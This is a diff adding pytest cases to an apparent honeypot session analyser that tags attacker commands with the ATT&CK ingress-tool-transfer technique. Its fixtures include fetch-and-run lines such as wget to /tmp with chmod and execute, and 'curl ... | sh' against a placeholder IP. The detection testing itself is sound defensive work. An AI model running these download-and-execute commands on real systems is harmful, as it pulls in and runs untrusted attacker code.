@@ -53,3 +53,41 @@ def test_discovery(line):
 @pytest.mark.parametrize("line", ["ls /proc", "echo uname", "cat /etc/passwd", "cd /proc"])
 def test_not_discovery(line):
     assert "T1082" not in tags(make_session([line]))
+
+
+# --- T1105 ingress tool transfer ---------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "cd /tmp; wget http://198.51.100.20/x86; chmod +x x86; ./x86",
+        "busybox wget http://198.51.100.20/x86",
+        "tftp -g -r x86 198.51.100.20",
+        "curl -O http://198.51.100.20/x86",
+        "curl -s http://198.51.100.20/x86 -o /tmp/x",
+        "curl http://198.51.100.20/x86 > /tmp/x",
+        "curl -fsSL http://198.51.100.20/i.sh | sh",
+        "scp user@198.51.100.20:/x /tmp/x",
+    ],
+)
+def test_ingress_tool_transfer(line):
+    assert tags(make_session([line]))["T1105"] == [line]
+
+
+@pytest.mark.parametrize("line", ["curl ipinfo.io", "wget", "echo wget http://x"])
+def test_not_ingress(line):
+    assert "T1105" not in tags(make_session([line]))
+
+
+def test_cowrie_download_record_is_evidence():
+    from helpers import T0
+
+    from honeylab.sessions import Download
+
+    s = make_session()
+    s.downloads = [
+        Download(T0, "http://198.51.100.20/x", "ab" * 32),
+        Download(T0, "http://y/z", None, True),
+    ]
+    assert tags(s)["T1105"] == ["http://198.51.100.20/x (" + "ab" * 32 + ")", "http://y/z (failed)"]
